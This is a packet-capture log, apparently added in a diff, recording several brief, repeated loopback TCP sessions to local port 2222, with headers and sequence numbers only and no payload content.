+2026-12-18 09:40:08.428472 IP 127.0.0.1.2222 > 127.0.0.1.49400: Flags [P.], seq 1618:1682, ack 1281, win 136, options [nop,nop,TS val 3985363702 ecr 168321168], length 64
+2026-12-18 09:40:08.428815 IP 127.0.0.1.49400 > 127.0.0.1.2222: Flags [P.], seq 1281:1377, ack 1682, win 129, options [nop,nop,TS val 168321168 ecr 3985363702], length 96
+2026-12-18 09:40:08.461623 IP 127.0.0.1.2222 > 127.0.0.1.49400: Flags [P.], seq 1682:1762, ack 1377, win 136, options [nop,nop,TS val 3985363735 ecr 168321168], length 80
+2026-12-18 09:40:08.504375 IP 127.0.0.1.49400 > 127.0.0.1.2222: Flags [.], ack 1762, win 129, options [nop,nop,TS val 168321244 ecr 3985363735], length 0
+2026-12-18 09:40:08.562048 IP 127.0.0.1.49400 > 127.0.0.1.2222: Flags [F.], seq 1377, ack 1762, win 129, options [nop,nop,TS val 168321301 ecr 3985363735], length 0
+2026-12-18 09:40:08.563030 IP 127.0.0.1.2222 > 127.0.0.1.49400: Flags [F.], seq 1762, ack 1378, win 136, options [nop,nop,TS val 3985363836 ecr 168321301], length 0
+2026-12-18 09:40:08.563053 IP 127.0.0.1.49400 > 127.0.0.1.2222: Flags [.], ack 1763, win 129, options [nop,nop,TS val 168321302 ecr 3985363836], length 0
+2026-12-18 09:40:08.712335 IP 127.0.0.1.49410 > 127.0.0.1.2222: Flags [S], seq 3834125296, win 65495, options [mss 65495,sackOK,TS val 3863419634 ecr 0,nop,wscale 9], length 0
+2026-12-18 09:40:08.712365 IP 127.0.0.1.2222 > 127.0.0.1.49410: Flags [S.], seq 2171261756, ack 3834125297, win 65483, options [mss 65495,sackOK,TS val 3515096754 ecr 3863419634,nop,wscale 9], length 0
+2026-12-18 09:40:08.712377 IP 127.0.0.1.49410 > 127.0.0.1.2222: Flags [.], ack 1, win 128, options [nop,nop,TS val 3863419634 ecr 3515096754], length 0
+2026-12-18 09:40:08.712894 IP 127.0.0.1.49410 > 127.0.0.1.2222: Flags [P.], seq 1:25, ack 1, win 128, options [nop,nop,TS val 3863419634 ecr 3515096754], length 24
+2026-12-18 09:40:08.712901 IP 127.0.0.1.2222 > 127.0.0.1.49410: Flags [.], ack 25, win 128, options [nop,nop,TS val 3515096754 ecr 3863419634], length 0
+2026-12-18 09:40:08.724394 IP 127.0.0.1.2222 > 127.0.0.1.49410: Flags [P.], seq 1:34, ack 25, win 128, options [nop,nop,TS val 3515096766 ecr 3863419634], length 33
+2026-12-18 09:40:08.724422 IP 127.0.0.1.49410 > 127.0.0.1.2222: Flags [.], ack 34, win 128, options [nop,nop,TS val 3863419646 ecr 3515096766], length 0
+2026-12-18 09:40:08.724517 IP 127.0.0.1.2222 > 127.0.0.1.49410: Flags [P.], seq 34:1026, ack 25, win 128, options [nop,nop,TS val 3515096766 ecr 3863419646], length 992
+2026-12-18 09:40:08.724521 IP 127.0.0.1.49410 > 127.0.0.1.2222: Flags [.], ack 1026, win 129, options [nop,nop,TS val 3863419646 ecr 3515096766], length 0
+2026-12-18 09:40:08.725012 IP 127.0.0.1.49410 > 127.0.0.1.2222: Flags [P.], seq 25:1153, ack 1026, win 129, options [nop,nop,TS val 3863419646 ecr 3515096766], length 1128
+2026-12-18 09:40:08.768233 IP 127.0.0.1.2222 > 127.0.0.1.49410: Flags [.], ack 1153, win 136, options [nop,nop,TS val 3515096810 ecr 3863419646], length 0
+2026-12-18 09:40:08.768250 IP 127.0.0.1.49410 > 127.0.0.1.2222: Flags [P.], seq 1153:1201, ack 1026, win 129, options [nop,nop,TS val 3863419690 ecr 3515096810], length 48
+2026-12-18 09:40:08.768277 IP 127.0.0.1.2222 > 127.0.0.1.49410: Flags [.], ack 1201, win 136, options [nop,nop,TS val 3515096810 ecr 3863419690], length 0
+2026-12-18 09:40:08.771800 IP 127.0.0.1.2222 > 127.0.0.1.49410: Flags [P.], seq 1026:1618, ack 1201, win 136, options [nop,nop,TS val 3515096813 ecr 3863419690], length 592
+2026-12-18 09:40:08.772352 IP 127.0.0.1.49410 > 127.0.0.1.2222: Flags [P.], seq 1201:1217, ack 1618, win 129, options [nop,nop,TS val 3863419694 ecr 3515096813], length 16
+2026-12-18 09:40:08.816216 IP 127.0.0.1.2222 > 127.0.0.1.49410: Flags [.], ack 1217, win 136, options [nop,nop,TS val 3515096858 ecr 3863419694], length 0
+2026-12-18 09:40:08.816245 IP 127.0.0.1.49410 > 127.0.0.1.2222: Flags [P.], seq 1217:1281, ack 1618, win 129, options [nop,nop,TS val 3863419738 ecr 3515096858], length 64
+2026-12-18 09:40:08.816276 IP 127.0.0.1.2222 > 127.0.0.1.49410: Flags [.], ack 1281, win 136, options [nop,nop,TS val 3515096858 ecr 3863419738], length 0
+2026-12-18 09:40:08.816366 IP 127.0.0.1.2222 > 127.0.0.1.49410: Flags [P.], seq 1618:1682, ack 1281, win 136, options [nop,nop,TS val 3515096858 ecr 3863419738], length 64
+2026-12-18 09:40:08.816935 IP 127.0.0.1.49410 > 127.0.0.1.2222: Flags [P.], seq 1281:1377, ack 1682, win 129, options [nop,nop,TS val 3863419738 ecr 3515096858], length 96
+2026-12-18 09:40:08.864244 IP 127.0.0.1.2222 > 127.0.0.1.49410: Flags [.], ack 1377, win 136, options [nop,nop,TS val 3515096906 ecr 3863419738], length 0
+2026-12-18 09:40:08.882513 IP 127.0.0.1.2222 > 127.0.0.1.49410: Flags [P.], seq 1682:1762, ack 1377, win 136, options [nop,nop,TS val 3515096924 ecr 3863419738], length 80
+2026-12-18 09:40:08.924300 IP 127.0.0.1.49410 > 127.0.0.1.2222: Flags [.], ack 1762, win 129, options [nop,nop,TS val 3863419846 ecr 3515096924], length 0
+2026-12-18 09:40:08.983076 IP 127.0.0.1.49410 > 127.0.0.1.2222: Flags [F.], seq 1377, ack 1762, win 129, options [nop,nop,TS val 3863419904 ecr 3515096924], length 0
+2026-12-18 09:40:08.984027 IP 127.0.0.1.2222 > 127.0.0.1.49410: Flags [F.], seq 1762, ack 1378, win 136, options [nop,nop,TS val 3515097025 ecr 3863419904], length 0
+2026-12-18 09:40:08.984049 IP 127.0.0.1.49410 > 127.0.0.1.2222: Flags [.], ack 1763, win 129, options [nop,nop,TS val 3863419905 ecr 3515097025], length 0
+2026-12-18 09:40:09.133368 IP 127.0.0.1.49422 > 127.0.0.1.2222: Flags [S], seq 2589829518, win 65495, options [mss 65495,sackOK,TS val 4232354312 ecr 0,nop,wscale 9], length 0
+2026-12-18 09:40:09.133388 IP 127.0.0.1.2222 > 127.0.0.1.49422: Flags [S.], seq 3322977614, ack 2589829519, win 65483, options [mss 65495,sackOK,TS val 2733128342 ecr 4232354312,nop,wscale 9], length 0
+2026-12-18 09:40:09.133401 IP 127.0.0.1.49422 > 127.0.0.1.2222: Flags [.], ack 1, win 128, options [nop,nop,TS val 4232354312 ecr 2733128342], length 0
+2026-12-18 09:40:09.134157 IP 127.0.0.1.49422 > 127.0.0.1.2222: Flags [P.], seq 1:25, ack 1, win 128, options [nop,nop,TS val 4232354313 ecr 2733128342], length 24
+2026-12-18 09:40:09.134166 IP 127.0.0.1.2222 > 127.0.0.1.49422: Flags [.], ack 25, win 128, options [nop,nop,TS val 2733128343 ecr 4232354313], length 0
+2026-12-18 09:40:09.147730 IP 127.0.0.1.2222 > 127.0.0.1.49422: Flags [P.], seq 1:34, ack 25, win 128, options [nop,nop,TS val 2733128356 ecr 4232354313], length 33
+2026-12-18 09:40:09.147776 IP 127.0.0.1.49422 > 127.0.0.1.2222: Flags [.], ack 34, win 128, options [nop,nop,TS val 4232354326 ecr 2733128356], length 0
+2026-12-18 09:40:09.147962 IP 127.0.0.1.2222 > 127.0.0.1.49422: Flags [P.], seq 34:1026, ack 25, win 128, options [nop,nop,TS val 2733128356 ecr 4232354326], length 992
+2026-12-18 09:40:09.147969 IP 127.0.0.1.49422 > 127.0.0.1.2222: Flags [.], ack 1026, win 129, options [nop,nop,TS val 4232354326 ecr 2733128356], length 0
+2026-12-18 09:40:09.148445 IP 127.0.0.1.49422 > 127.0.0.1.2222: Flags [P.], seq 25:1153, ack 1026, win 129, options [nop,nop,TS val 4232354327 ecr 2733128356], length 1128
+2026-12-18 09:40:09.192197 IP 127.0.0.1.2222 > 127.0.0.1.49422: Flags [.], ack 1153, win 136, options [nop,nop,TS val 2733128401 ecr 4232354327], length 0
+2026-12-18 09:40:09.192214 IP 127.0.0.1.49422 > 127.0.0.1.2222: Flags [P.], seq 1153:1201, ack 1026, win 129, options [nop,nop,TS val 4232354371 ecr 2733128401], length 48
+2026-12-18 09:40:09.192250 IP 127.0.0.1.2222 > 127.0.0.1.49422: Flags [.], ack 1201, win 136, options [nop,nop,TS val 2733128401 ecr 4232354371], length 0
+2026-12-18 09:40:09.197251 IP 127.0.0.1.2222 > 127.0.0.1.49422: Flags [P.], seq 1026:1618, ack 1201, win 136, options [nop,nop,TS val 2733128406 ecr 4232354371], length 592
+2026-12-18 09:40:09.197702 IP 127.0.0.1.49422 > 127.0.0.1.2222: Flags [P.], seq 1201:1217, ack 1618, win 129, options [nop,nop,TS val 4232354376 ecr 2733128406], length 16
+2026-12-18 09:40:09.240188 IP 127.0.0.1.2222 > 127.0.0.1.49422: Flags [.], ack 1217, win 136, options [nop,nop,TS val 2733128449 ecr 4232354376], length 0
+2026-12-18 09:40:09.240208 IP 127.0.0.1.49422 > 127.0.0.1.2222: Flags [P.], seq 1217:1281, ack 1618, win 129, options [nop,nop,TS val 4232354419 ecr 2733128449], length 64
+2026-12-18 09:40:09.240238 IP 127.0.0.1.2222 > 127.0.0.1.49422: Flags [.], ack 1281, win 136, options [nop,nop,TS val 2733128449 ecr 4232354419], length 0
+2026-12-18 09:40:09.240326 IP 127.0.0.1.2222 > 127.0.0.1.49422: Flags [P.], seq 1618:1682, ack 1281, win 136, options [nop,nop,TS val 2733128449 ecr 4232354419], length 64
+2026-12-18 09:40:09.240604 IP 127.0.0.1.49422 > 127.0.0.1.2222: Flags [P.], seq 1281:1377, ack 1682, win 129, options [nop,nop,TS val 4232354419 ecr 2733128449], length 96
+2026-12-18 09:40:09.273496 IP 127.0.0.1.2222 > 127.0.0.1.49422: Flags [P.], seq 1682:1762, ack 1377, win 136, options [nop,nop,TS val 2733128482 ecr 4232354419], length 80
+2026-12-18 09:40:09.320254 IP 127.0.0.1.49422 > 127.0.0.1.2222: Flags [.], ack 1762, win 129, options [nop,nop,TS val 4232354499 ecr 2733128482], length 0
+2026-12-18 09:40:09.373912 IP 127.0.0.1.49422 > 127.0.0.1.2222: Flags [F.], seq 1377, ack 1762, win 129, options [nop,nop,TS val 4232354552 ecr 2733128482], length 0
+2026-12-18 09:40:09.374962 IP 127.0.0.1.2222 > 127.0.0.1.49422: Flags [F.], seq 1762, ack 1378, win 136, options [nop,nop,TS val 2733128583 ecr 4232354552], length 0
+2026-12-18 09:40:09.374994 IP 127.0.0.1.49422 > 127.0.0.1.2222: Flags [.], ack 1763, win 129, options [nop,nop,TS val 4232354553 ecr 2733128583], length 0
+2026-12-18 09:40:09.524182 IP 127.0.0.1.49438 > 127.0.0.1.2222: Flags [S], seq 2593718814, win 65495, options [mss 65495,sackOK,TS val 3213983671 ecr 0,nop,wscale 9], length 0
+2026-12-18 09:40:09.524200 IP 127.0.0.1.2222 > 127.0.0.1.49438: Flags [S.], seq 1914650361, ack 2593718815, win 65483, options [mss 65495,sackOK,TS val 1777386587 ecr 3213983671,nop,wscale 9], length 0
+2026-12-18 09:40:09.524212 IP 127.0.0.1.49438 > 127.0.0.1.2222: Flags [.], ack 1, win 128, options [nop,nop,TS val 3213983671 ecr 1777386587], length 0
+2026-12-18 09:40:09.524786 IP 127.0.0.1.49438 > 127.0.0.1.2222: Flags [P.], seq 1:25, ack 1, win 128, options [nop,nop,TS val 3213983671 ecr 1777386587], length 24
+2026-12-18 09:40:09.524795 IP 127.0.0.1.2222 > 127.0.0.1.49438: Flags [.], ack 25, win 128, options [nop,nop,TS val 1777386587 ecr 3213983671], length 0
+2026-12-18 09:40:09.537050 IP 127.0.0.1.2222 > 127.0.0.1.49438: Flags [P.], seq 1:34, ack 25, win 128, options [nop,nop,TS val 1777386599 ecr 3213983671], length 33
+2026-12-18 09:40:09.537080 IP 127.0.0.1.49438 > 127.0.0.1.2222: Flags [.], ack 34, win 128, options [nop,nop,TS val 3213983683 ecr 1777386599], length 0
+2026-12-18 09:40:09.537259 IP 127.0.0.1.2222 > 127.0.0.1.49438: Flags [P.], seq 34:1026, ack 25, win 128, options [nop,nop,TS val 1777386600 ecr 3213983683], length 992
+2026-12-18 09:40:09.537265 IP 127.0.0.1.49438 > 127.0.0.1.2222: Flags [.], ack 1026, win 129, options [nop,nop,TS val 3213983684 ecr 1777386600], length 0
+2026-12-18 09:40:09.537758 IP 127.0.0.1.49438 > 127.0.0.1.2222: Flags [P.], seq 25:1153, ack 1026, win 129, options [nop,nop,TS val 3213983684 ecr 1777386600], length 1128
+2026-12-18 09:40:09.584157 IP 127.0.0.1.2222 > 127.0.0.1.49438: Flags [.], ack 1153, win 136, options [nop,nop,TS val 1777386647 ecr 3213983684], length 0
+2026-12-18 09:40:09.584172 IP 127.0.0.1.49438 > 127.0.0.1.2222: Flags [P.], seq 1153:1201, ack 1026, win 129, options [nop,nop,TS val 3213983731 ecr 1777386647], length 48
+2026-12-18 09:40:09.584193 IP 127.0.0.1.2222 > 127.0.0.1.49438: Flags [.], ack 1201, win 136, options [nop,nop,TS val 1777386647 ecr 3213983731], length 0
+2026-12-18 09:40:09.587892 IP 127.0.0.1.2222 > 127.0.0.1.49438: Flags [P.], seq 1026:1618, ack 1201, win 136, options [nop,nop,TS val 1777386650 ecr 3213983731], length 592
+2026-12-18 09:40:09.588383 IP 127.0.0.1.49438 > 127.0.0.1.2222: Flags [P.], seq 1201:1217, ack 1618, win 129, options [nop,nop,TS val 3213983735 ecr 1777386650], length 16
+2026-12-18 09:40:09.632262 IP 127.0.0.1.2222 > 127.0.0.1.49438: Flags [.], ack 1217, win 136, options [nop,nop,TS val 1777386695 ecr 3213983735], length 0
+2026-12-18 09:40:09.632281 IP 127.0.0.1.49438 > 127.0.0.1.2222: Flags [P.], seq 1217:1281, ack 1618, win 129, options [nop,nop,TS val 3213983779 ecr 1777386695], length 64
+2026-12-18 09:40:09.632314 IP 127.0.0.1.2222 > 127.0.0.1.49438: Flags [.], ack 1281, win 136, options [nop,nop,TS val 1777386695 ecr 3213983779], length 0
+2026-12-18 09:40:09.632391 IP 127.0.0.1.2222 > 127.0.0.1.49438: Flags [P.], seq 1618:1682, ack 1281, win 136, options [nop,nop,TS val 1777386695 ecr 3213983779], length 64
+2026-12-18 09:40:09.632652 IP 127.0.0.1.49438 > 127.0.0.1.2222: Flags [P.], seq 1281:1377, ack 1682, win 129, options [nop,nop,TS val 3213983779 ecr 1777386695], length 96
+2026-12-18 09:40:09.665570 IP 127.0.0.1.2222 > 127.0.0.1.49438: Flags [P.], seq 1682:1762, ack 1377, win 136, options [nop,nop,TS val 1777386728 ecr 3213983779], length 80
+2026-12-18 09:40:09.708210 IP 127.0.0.1.49438 > 127.0.0.1.2222: Flags [.], ack 1762, win 129, options [nop,nop,TS val 3213983855 ecr 1777386728], length 0
+2026-12-18 09:40:09.766000 IP 127.0.0.1.49438 > 127.0.0.1.2222: Flags [F.], seq 1377, ack 1762, win 129, options [nop,nop,TS val 3213983912 ecr 1777386728], length 0
+2026-12-18 09:40:09.767393 IP 127.0.0.1.2222 > 127.0.0.1.49438: Flags [F.], seq 1762, ack 1378, win 136, options [nop,nop,TS val 1777386830 ecr 3213983912], length 0
+2026-12-18 09:40:09.767416 IP 127.0.0.1.49438 > 127.0.0.1.2222: Flags [.], ack 1763, win 129, options [nop,nop,TS val 3213983914 ecr 1777386830], length 0
+2026-12-18 09:40:09.916297 IP 127.0.0.1.49450 > 127.0.0.1.2222: Flags [S], seq 899131759, win 65495, options [mss 65495,sackOK,TS val 1387456735 ecr 0,nop,wscale 9], length 0
+2026-12-18 09:40:09.916310 IP 127.0.0.1.2222 > 127.0.0.1.49450: Flags [S.], seq 2672370891, ack 899131760, win 65483, options [mss 65495,sackOK,TS val 654143149 ecr 1387456735,nop,wscale 9], length 0
+2026-12-18 09:40:09.916320 IP 127.0.0.1.49450 > 127.0.0.1.2222: Flags [.], ack 1, win 128, options [nop,nop,TS val 1387456735 ecr 654143149], length 0
+2026-12-18 09:40:09.916802 IP 127.0.0.1.49450 > 127.0.0.1.2222: Flags [P.], seq 1:25, ack 1, win 128, options [nop,nop,TS val 1387456735 ecr 654143149], length 24
+2026-12-18 09:40:09.916809 IP 127.0.0.1.2222 > 127.0.0.1.49450: Flags [.], ack 25, win 128, options [nop,nop,TS val 654143149 ecr 1387456735], length 0
+2026-12-18 09:40:09.928203 IP 127.0.0.1.2222 > 127.0.0.1.49450: Flags [P.], seq 1:34, ack 25, win 128, options [nop,nop,TS val 654143161 ecr 1387456735], length 33
+2026-12-18 09:40:09.928221 IP 127.0.0.1.49450 > 127.0.0.1.2222: Flags [.], ack 34, win 128, options [nop,nop,TS val 1387456747 ecr 654143161], length 0
+2026-12-18 09:40:09.928329 IP 127.0.0.1.2222 > 127.0.0.1.49450: Flags [P.], seq 34:1026, ack 25, win 128, options [nop,nop,TS val 654143161 ecr 1387456747], length 992
+2026-12-18 09:40:09.928332 IP 127.0.0.1.49450 > 127.0.0.1.2222: Flags [.], ack 1026, win 129, options [nop,nop,TS val 1387456747 ecr 654143161], length 0
+2026-12-18 09:40:09.928886 IP 127.0.0.1.49450 > 127.0.0.1.2222: Flags [P.], seq 25:1153, ack 1026, win 129, options [nop,nop,TS val 1387456747 ecr 654143161], length 1128
+2026-12-18 09:40:09.972262 IP 127.0.0.1.2222 > 127.0.0.1.49450: Flags [.], ack 1153, win 136, options [nop,nop,TS val 654143205 ecr 1387456747], length 0
+2026-12-18 09:40:09.972286 IP 127.0.0.1.49450 > 127.0.0.1.2222: Flags [P.], seq 1153:1201, ack 1026, win 129, options [nop,nop,TS val 1387456791 ecr 654143205], length 48
+2026-12-18 09:40:09.972349 IP 127.0.0.1.2222 > 127.0.0.1.49450: Flags [.], ack 1201, win 136, options [nop,nop,TS val 654143205 ecr 1387456791], length 0
+2026-12-18 09:40:09.977818 IP 127.0.0.1.2222 > 127.0.0.1.49450: Flags [P.], seq 1026:1618, ack 1201, win 136, options [nop,nop,TS val 654143210 ecr 1387456791], length 592
+2026-12-18 09:40:09.978466 IP 127.0.0.1.49450 > 127.0.0.1.2222: Flags [P.], seq 1201:1217, ack 1618, win 129, options [nop,nop,TS val 1387456797 ecr 654143210], length 16
+2026-12-18 09:40:10.020220 IP 127.0.0.1.2222 > 127.0.0.1.49450: Flags [.], ack 1217, win 136, options [nop,nop,TS val 654143253 ecr 1387456797], length 0
+2026-12-18 09:40:10.020241 IP 127.0.0.1.49450 > 127.0.0.1.2222: Flags [P.], seq 1217:1281, ack 1618, win 129, options [nop,nop,TS val 1387456839 ecr 654143253], length 64
+2026-12-18 09:40:10.020264 IP 127.0.0.1.2222 > 127.0.0.1.49450: Flags [.], ack 1281, win 136, options [nop,nop,TS val 654143253 ecr 1387456839], length 0
+2026-12-18 09:40:10.020411 IP 127.0.0.1.2222 > 127.0.0.1.49450: Flags [P.], seq 1618:1682, ack 1281, win 136, options [nop,nop,TS val 654143253 ecr 1387456839], length 64
+2026-12-18 09:40:10.020759 IP 127.0.0.1.49450 > 127.0.0.1.2222: Flags [P.], seq 1281:1377, ack 1682, win 129, options [nop,nop,TS val 1387456839 ecr 654143253], length 96
+2026-12-18 09:40:10.053805 IP 127.0.0.1.2222 > 127.0.0.1.49450: Flags [P.], seq 1682:1762, ack 1377, win 136, options [nop,nop,TS val 654143286 ecr 1387456839], length 80
+2026-12-18 09:40:10.100174 IP 127.0.0.1.49450 > 127.0.0.1.2222: Flags [.], ack 1762, win 129, options [nop,nop,TS val 1387456919 ecr 654143286], length 0
+2026-12-18 09:40:10.154293 IP 127.0.0.1.49450 > 127.0.0.1.2222: Flags [F.], seq 1377, ack 1762, win 129, options [nop,nop,TS val 1387456973 ecr 654143286], length 0
+2026-12-18 09:40:10.155655 IP 127.0.0.1.2222 > 127.0.0.1.49450: Flags [F.], seq 1762, ack 1378, win 136, options [nop,nop,TS val 654143388 ecr 1387456973], length 0
+2026-12-18 09:40:10.155681 IP 127.0.0.1.49450 > 127.0.0.1.2222: Flags [.], ack 1763, win 129, options [nop,nop,TS val 1387456974 ecr 654143388], length 0
+2026-12-18 09:40:10.304650 IP 127.0.0.1.49460 > 127.0.0.1.2222: Flags [S], seq 161196975, win 65495, options [mss 65495,sackOK,TS val 108080640 ecr 0,nop,wscale 9], length 0
+2026-12-18 09:40:10.304670 IP 127.0.0.1.2222 > 127.0.0.1.49460: Flags [S.], seq 2283462410, ack 161196976, win 65483, options [mss 65495,sackOK,TS val 437697103 ecr 108080640,nop,wscale 9], length 0
+2026-12-18 09:40:10.304686 IP 127.0.0.1.49460 > 127.0.0.1.2222: Flags [.], ack 1, win 128, options [nop,nop,TS val 108080640 ecr 437697103], length 0
+2026-12-18 09:40:10.305585 IP 127.0.0.1.49460 > 127.0.0.1.2222: Flags [P.], seq 1:25, ack 1, win 128, options [nop,nop,TS val 108080641 ecr 437697103], length 24
+2026-12-18 09:40:10.305605 IP 127.0.0.1.2222 > 127.0.0.1.49460: Flags [.], ack 25, win 128, options [nop,nop,TS val 437697104 ecr 108080641], length 0
+2026-12-18 09:40:10.319770 IP 127.0.0.1.2222 > 127.0.0.1.49460: Flags [P.], seq 1:34, ack 25, win 128, options [nop,nop,TS val 437697118 ecr 108080641], length 33
+2026-12-18 09:40:10.319808 IP 127.0.0.1.49460 > 127.0.0.1.2222: Flags [.], ack 34, win 128, options [nop,nop,TS val 108080655 ecr 437697118], length 0
+2026-12-18 09:40:10.319922 IP 127.0.0.1.2222 > 127.0.0.1.49460: Flags [P.], seq 34:1026, ack 25, win 128, options [nop,nop,TS val 437697118 ecr 108080655], length 992
+2026-12-18 09:40:10.319926 IP 127.0.0.1.49460 > 127.0.0.1.2222: Flags [.], ack 1026, win 129, options [nop,nop,TS val 108080655 ecr 437697118], length 0
+2026-12-18 09:40:10.320382 IP 127.0.0.1.49460 > 127.0.0.1.2222: Flags [P.], seq 25:1153, ack 1026, win 129, options [nop,nop,TS val 108080656 ecr 437697118], length 1128
+2026-12-18 09:40:10.364244 IP 127.0.0.1.2222 > 127.0.0.1.49460: Flags [.], ack 1153, win 136, options [nop,nop,TS val 437697163 ecr 108080656], length 0
+2026-12-18 09:40:10.364266 IP 127.0.0.1.49460 > 127.0.0.1.2222: Flags [P.], seq 1153:1201, ack 1026, win 129, options [nop,nop,TS val 108080700 ecr 437697163], length 48
+2026-12-18 09:40:10.364292 IP 127.0.0.1.2222 > 127.0.0.1.49460: Flags [.], ack 1201, win 136, options [nop,nop,TS val 437697163 ecr 108080700], length 0
+2026-12-18 09:40:10.369252 IP 127.0.0.1.2222 > 127.0.0.1.49460: Flags [P.], seq 1026:1618, ack 1201, win 136, options [nop,nop,TS val 437697168 ecr 108080700], length 592
+2026-12-18 09:40:10.369674 IP 127.0.0.1.49460 > 127.0.0.1.2222: Flags [P.], seq 1201:1217, ack 1618, win 129, options [nop,nop,TS val 108080705 ecr 437697168], length 16
+2026-12-18 09:40:10.412369 IP 127.0.0.1.2222 > 127.0.0.1.49460: Flags [.], ack 1217, win 136, options [nop,nop,TS val 437697211 ecr 108080705], length 0
+2026-12-18 09:40:10.412396 IP 127.0.0.1.49460 > 127.0.0.1.2222: Flags [P.], seq 1217:1281, ack 1618, win 129, options [nop,nop,TS val 108080748 ecr 437697211], length 64
+2026-12-18 09:40:10.412452 IP 127.0.0.1.2222 > 127.0.0.1.49460: Flags [.], ack 1281, win 136, options [nop,nop,TS val 437697211 ecr 108080748], length 0
+2026-12-18 09:40:10.412551 IP 127.0.0.1.2222 > 127.0.0.1.49460: Flags [P.], seq 1618:1682, ack 1281, win 136, options [nop,nop,TS val 437697211 ecr 108080748], length 64
+2026-12-18 09:40:10.412944 IP 127.0.0.1.49460 > 127.0.0.1.2222: Flags [P.], seq 1281:1377, ack 1682, win 129, options [nop,nop,TS val 108080748 ecr 437697211], length 96
+2026-12-18 09:40:10.460314 IP 127.0.0.1.2222 > 127.0.0.1.49460: Flags [.], ack 1377, win 136, options [nop,nop,TS val 437697259 ecr 108080748], length 0
+2026-12-18 09:40:10.478538 IP 127.0.0.1.2222 > 127.0.0.1.49460: Flags [P.], seq 1682:1762, ack 1377, win 136, options [nop,nop,TS val 437697277 ecr 108080748], length 80
+2026-12-18 09:40:10.520265 IP 127.0.0.1.49460 > 127.0.0.1.2222: Flags [.], ack 1762, win 129, options [nop,nop,TS val 108080856 ecr 437697277], length 0
+2026-12-18 09:40:10.579199 IP 127.0.0.1.49460 > 127.0.0.1.2222: Flags [F.], seq 1377, ack 1762, win 129, options [nop,nop,TS val 108080915 ecr 437697277], length 0
+2026-12-18 09:40:10.581521 IP 127.0.0.1.2222 > 127.0.0.1.49460: Flags [F.], seq 1762, ack 1378, win 136, options [nop,nop,TS val 437697380 ecr 108080915], length 0
+2026-12-18 09:40:10.581563 IP 127.0.0.1.49460 > 127.0.0.1.2222: Flags [.], ack 1763, win 129, options [nop,nop,TS val 108080917 ecr 437697380], length 0
+2026-12-18 09:40:10.729584 IP 127.0.0.1.49472 > 127.0.0.1.2222: Flags [S], seq 2852325891, win 65495, options [mss 65495,sackOK,TS val 969076297 ecr 0,nop,wscale 9], length 0
+2026-12-18 09:40:10.729625 IP 127.0.0.1.2222 > 127.0.0.1.49472: Flags [S.], seq 4187204584, ack 2852325892, win 65483, options [mss 65495,sackOK,TS val 705444419 ecr 969076297,nop,wscale 9], length 0
+2026-12-18 09:40:10.729648 IP 127.0.0.1.49472 > 127.0.0.1.2222: Flags [.], ack 1, win 128, options [nop,nop,TS val 969076297 ecr 705444419], length 0
+2026-12-18 09:40:10.730440 IP 127.0.0.1.49472 > 127.0.0.1.2222: Flags [P.], seq 1:25, ack 1, win 128, options [nop,nop,TS val 969076298 ecr 705444419], length 24
+2026-12-18 09:40:10.730583 IP 127.0.0.1.2222 > 127.0.0.1.49472: Flags [.], ack 25, win 128, options [nop,nop,TS val 705444420 ecr 969076298], length 0
+2026-12-18 09:40:10.743780 IP 127.0.0.1.2222 > 127.0.0.1.49472: Flags [P.], seq 1:34, ack 25, win 128, options [nop,nop,TS val 705444433 ecr 969076298], length 33
+2026-12-18 09:40:10.743838 IP 127.0.0.1.49472 > 127.0.0.1.2222: Flags [.], ack 34, win 128, options [nop,nop,TS val 969076311 ecr 705444433], length 0
+2026-12-18 09:40:10.743936 IP 127.0.0.1.2222 > 127.0.0.1.49472: Flags [P.], seq 34:1026, ack 25, win 128, options [nop,nop,TS val 705444433 ecr 969076311], length 992
+2026-12-18 09:40:10.743940 IP 127.0.0.1.49472 > 127.0.0.1.2222: Flags [.], ack 1026, win 129, options [nop,nop,TS val 969076311 ecr 705444433], length 0
+2026-12-18 09:40:10.744793 IP 127.0.0.1.49472 > 127.0.0.1.2222: Flags [P.], seq 25:1153, ack 1026, win 129, options [nop,nop,TS val 969076312 ecr 705444433], length 1128
+2026-12-18 09:40:10.788175 IP 127.0.0.1.2222 > 127.0.0.1.49472: Flags [.], ack 1153, win 136, options [nop,nop,TS val 705444478 ecr 969076312], length 0
+2026-12-18 09:40:10.788191 IP 127.0.0.1.49472 > 127.0.0.1.2222: Flags [P.], seq 1153:1201, ack 1026, win 129, options [nop,nop,TS val 969076356 ecr 705444478], length 48
+2026-12-18 09:40:10.788213 IP 127.0.0.1.2222 > 127.0.0.1.49472: Flags [.], ack 1201, win 136, options [nop,nop,TS val 705444478 ecr 969076356], length 0
+2026-12-18 09:40:10.791649 IP 127.0.0.1.2222 > 127.0.0.1.49472: Flags [P.], seq 1026:1618, ack 1201, win 136, options [nop,nop,TS val 705444481 ecr 969076356], length 592
+2026-12-18 09:40:10.792154 IP 127.0.0.1.49472 > 127.0.0.1.2222: Flags [P.], seq 1201:1217, ack 1618, win 129, options [nop,nop,TS val 969076359 ecr 705444481], length 16
+2026-12-18 09:40:10.832362 IP 127.0.0.1.2222 > 127.0.0.1.49472: Flags [.], ack 1217, win 136, options [nop,nop,TS val 705444522 ecr 969076359], length 0
+2026-12-18 09:40:10.832402 IP 127.0.0.1.49472 > 127.0.0.1.2222: Flags [P.], seq 1217:1281, ack 1618, win 129, options [nop,nop,TS val 969076400 ecr 705444522], length 64
+2026-12-18 09:40:10.832462 IP 127.0.0.1.2222 > 127.0.0.1.49472: Flags [.], ack 1281, win 136, options [nop,nop,TS val 705444522 ecr 969076400], length 0
+2026-12-18 09:40:10.832728 IP 127.0.0.1.2222 > 127.0.0.1.49472: Flags [P.], seq 1618:1682, ack 1281, win 136, options [nop,nop,TS val 705444522 ecr 969076400], length 64
+2026-12-18 09:40:10.833271 IP 127.0.0.1.49472 > 127.0.0.1.2222: Flags [P.], seq 1281:1377, ack 1682, win 129, options [nop,nop,TS val 969076401 ecr 705444522], length 96
+2026-12-18 09:40:10.876294 IP 127.0.0.1.2222 > 127.0.0.1.49472: Flags [.], ack 1377, win 136, options [nop,nop,TS val 705444566 ecr 969076401], length 0
+2026-12-18 09:40:10.898963 IP 127.0.0.1.2222 > 127.0.0.1.49472: Flags [P.], seq 1682:1762, ack 1377, win 136, options [nop,nop,TS val 705444588 ecr 969076401], length 80
+2026-12-18 09:40:10.940389 IP 127.0.0.1.49472 > 127.0.0.1.2222: Flags [.], ack 1762, win 129, options [nop,nop,TS val 969076508 ecr 705444588], length 0
